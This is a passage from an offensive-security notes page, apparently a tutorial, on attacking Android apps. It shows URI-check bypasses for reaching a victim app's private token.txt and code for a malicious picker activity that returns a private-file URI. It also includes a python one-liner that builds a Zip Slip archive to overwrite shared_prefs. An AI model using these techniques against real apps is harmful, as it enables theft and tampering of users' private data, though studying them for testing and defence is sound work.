+<p>We can do the same with the providers of the victim, even with <code>android:exported="false"</code>. In this case the request comes from the victim itself, so it is allowed: <code>content://com.example.victim.files/files/token.txt</code>.</p>
+<p>Opening the file is only half of the attack: we also need a way to get the content. Here it’s the result of the activity, but it can be an upload, a message or a copy in a shared folder.</p>
+<p>If the app checks the URI, try to write the same path in another way:</p>
+<ul>
+<li>If <code>file:///data/data/&lt;package&gt;/</code> is blocked, use <code>file:///data/user/0/&lt;package&gt;/</code>.</li>
+<li>If <code>file://</code> is blocked, use <code>content://</code> with a provider of the victim.</li>
+<li>If the authority of the provider is blocked, use <code>content://0@com.example.victim.files/files/token.txt</code>. <code>0</code> is the ID of the main Android user, and <a href="https://cs.android.com/android/platform/superproject/+/android-16.0.0_r1:frameworks/base/core/java/android/content/ContentProvider.java;l=2871-2875">Android removes this part</a> before looking for the provider. This works if the app compares <code>getAuthority()</code>, which returns <code>0@com.example.victim.files</code>. The correct check uses <code>getHost()</code>, which returns only <code>com.example.victim.files</code>.</li>
+</ul>
+<h3 id="return-a-malicious-uri-from-a-picker">Return a malicious URI from a picker</h3>
+<p>In the previous case we started the activity of the victim. The same problem exists in the opposite direction, when the victim asks for a file:</p>
+<div class="sourceCode" id="cb9"><pre class="sourceCode java"><code class="sourceCode java"><span id="cb9-1"><a href="#cb9-1" aria-hidden="true" tabindex="-1"></a>Intent intent <span class="op">=</span> <span class="kw">new</span> <span class="fu">Intent</span><span class="op">(</span>Intent<span class="op">.</span><span class="fu">ACTION_PICK</span><span class="op">);</span></span>
+<span id="cb9-2"><a href="#cb9-2" aria-hidden="true" tabindex="-1"></a>intent<span class="op">.</span><span class="fu">setType</span><span class="op">(</span><span class="st">&quot;image/*&quot;</span><span class="op">);</span></span>
+<span id="cb9-3"><a href="#cb9-3" aria-hidden="true" tabindex="-1"></a><span class="fu">startActivityForResult</span><span class="op">(</span>intent<span class="op">,</span> <span class="dv">1</span><span class="op">);</span></span></code></pre></div>
+<p>This is an implicit intent, so any app can answer. We just need to register an activity for the same action:</p>
+<div class="sourceCode" id="cb10"><pre class="sourceCode xml"><code class="sourceCode xml"><span id="cb10-1"><a href="#cb10-1" aria-hidden="true" tabindex="-1"></a>&lt;<span class="kw">activity</span></span>
+<span id="cb10-2"><a href="#cb10-2" aria-hidden="true" tabindex="-1"></a><span class="ot">    android:name=</span><span class="st">&quot;.PickerActivity&quot;</span></span>
+<span id="cb10-3"><a href="#cb10-3" aria-hidden="true" tabindex="-1"></a><span class="ot">    android:exported=</span><span class="st">&quot;true&quot;</span>&gt;</span>
+<span id="cb10-4"><a href="#cb10-4" aria-hidden="true" tabindex="-1"></a>    &lt;<span class="kw">intent-filter</span>&gt;</span>
+<span id="cb10-5"><a href="#cb10-5" aria-hidden="true" tabindex="-1"></a>        &lt;<span class="kw">action</span><span class="ot"> android:name=</span><span class="st">&quot;android.intent.action.PICK&quot;</span> /&gt;</span>
+<span id="cb10-6"><a href="#cb10-6" aria-hidden="true" tabindex="-1"></a>        &lt;<span class="kw">category</span><span class="ot"> android:name=</span><span class="st">&quot;android.intent.category.DEFAULT&quot;</span> /&gt;</span>
+<span id="cb10-7"><a href="#cb10-7" aria-hidden="true" tabindex="-1"></a>        &lt;<span class="kw">data</span><span class="ot"> android:mimeType=</span><span class="st">&quot;image/*&quot;</span> /&gt;</span>
+<span id="cb10-8"><a href="#cb10-8" aria-hidden="true" tabindex="-1"></a>    &lt;/<span class="kw">intent-filter</span>&gt;</span>
+<span id="cb10-9"><a href="#cb10-9" aria-hidden="true" tabindex="-1"></a>&lt;/<span class="kw">activity</span>&gt;</span></code></pre></div>
+<p>When the user selects our app from the list, instead of an image we return a private file of the victim:</p>
+<div class="sourceCode" id="cb11"><pre class="sourceCode java"><code class="sourceCode java"><span id="cb11-1"><a href="#cb11-1" aria-hidden="true" tabindex="-1"></a>Intent result <span class="op">=</span> <span class="kw">new</span> <span class="fu">Intent</span><span class="op">();</span></span>
+<span id="cb11-2"><a href="#cb11-2" aria-hidden="true" tabindex="-1"></a>result<span class="op">.</span><span class="fu">setData</span><span class="op">(</span>Uri<span class="op">.</span><span class="fu">parse</span><span class="op">(</span><span class="st">&quot;file:///data/data/com.example.victim/files/token.txt&quot;</span><span class="op">));</span></span>
+<span id="cb11-3"><a href="#cb11-3" aria-hidden="true" tabindex="-1"></a><span class="fu">setResult</span><span class="op">(</span>RESULT_OK<span class="op">,</span> result<span class="op">);</span></span>
+<span id="cb11-4"><a href="#cb11-4" aria-hidden="true" tabindex="-1"></a><span class="fu">finish</span><span class="op">();</span></span></code></pre></div>
+<p>If the victim uploads the image, for example as a profile picture, it uploads its own private file.</p>
+<h3 id="overwrite-a-private-file-through-an-archive-zip-slip">Overwrite a private file through an archive (Zip Slip)</h3>
+<p>Some apps extract the archive they receive, for example to restore a backup or import a theme:</p>
+<div class="sourceCode" id="cb12"><pre class="sourceCode java"><code class="sourceCode java"><span id="cb12-1"><a href="#cb12-1" aria-hidden="true" tabindex="-1"></a><span class="bu">ZipInputStream</span> zip <span class="op">=</span> <span class="kw">new</span> <span class="bu">ZipInputStream</span><span class="op">(</span><span class="fu">getContentResolver</span><span class="op">().</span><span class="fu">openInputStream</span><span class="op">(</span>uri<span class="op">));</span></span>
+<span id="cb12-2"><a href="#cb12-2" aria-hidden="true" tabindex="-1"></a><span class="bu">ZipEntry</span> entry<span class="op">;</span></span>
+<span id="cb12-3"><a href="#cb12-3" aria-hidden="true" tabindex="-1"></a><span class="cf">while</span> <span class="op">((</span>entry <span class="op">=</span> zip<span class="op">.</span><span class="fu">getNextEntry</span><span class="op">())</span> <span class="op">!=</span> <span class="kw">null</span><span class="op">)</span> <span class="op">{</span></span>
+<span id="cb12-4"><a href="#cb12-4" aria-hidden="true" tabindex="-1"></a>    <span class="bu">File</span> file <span class="op">=</span> <span class="kw">new</span> <span class="bu">File</span><span class="op">(</span>destination<span class="op">,</span> entry<span class="op">.</span><span class="fu">getName</span><span class="op">());</span></span>
+<span id="cb12-5"><a href="#cb12-5" aria-hidden="true" tabindex="-1"></a>    <span class="cf">try</span> <span class="op">(</span><span class="bu">OutputStream</span> out <span class="op">=</span> <span class="kw">new</span> <span class="bu">FileOutputStream</span><span class="op">(</span>file<span class="op">))</span> <span class="op">{</span></span>
+<span id="cb12-6"><a href="#cb12-6" aria-hidden="true" tabindex="-1"></a>        FileUtils<span class="op">.</span><span class="fu">copy</span><span class="op">(</span>zip<span class="op">,</span> out<span class="op">);</span></span>
+<span id="cb12-7"><a href="#cb12-7" aria-hidden="true" tabindex="-1"></a>    <span class="op">}</span></span>
+<span id="cb12-8"><a href="#cb12-8" aria-hidden="true" tabindex="-1"></a><span class="op">}</span></span></code></pre></div>
+<p>This is the same problem as the first case, but the name is inside the archive. Each entry has its own name, and it can contain <code>../</code>. The number of <code>../</code> depends on the directory where the app extracts the files.</p>
+<div class="sourceCode" id="cb13"><pre class="sourceCode sh"><code class="sourceCode bash"><span id="cb13-1"><a href="#cb13-1" aria-hidden="true" tabindex="-1"></a><span class="ex">python3</span> <span class="at">-c</span> <span class="st">&quot;import zipfile; z = zipfile.ZipFile(&#39;evil.zip&#39;, &#39;w&#39;); z.write(&#39;config.xml&#39;, &#39;../../shared_prefs/config.xml&#39;); z.close()&quot;</span></span></code></pre></div>
+<p><strong>Requirements:</strong></p>
+<ul>
+<li>The app has <code>targetSdkVersion</code> &lt; 34 or it’s installed on Android 13 or lower. In the other cases, <a href="https://developer.android.com/about/versions/14/behavior-changes-14#zip-path-traversal">Android throws a <code>ZipException</code></a> if a name contains <code>..</code> or starts with <code>/</code>.
+<ul>
+<li>An app can disable this protection with <code>ZipPathValidator.clearCallback()</code>, so search for it in the code.</li>
+</ul></li>
+</ul>
+  </main>
+  <footer>
+    <a href="https://github.com/frankheat/offsecnotes">source</a> ·
+    <a href="https://github.com/frankheat">frankheat</a>
+  </footer>
+</body>
+</html>
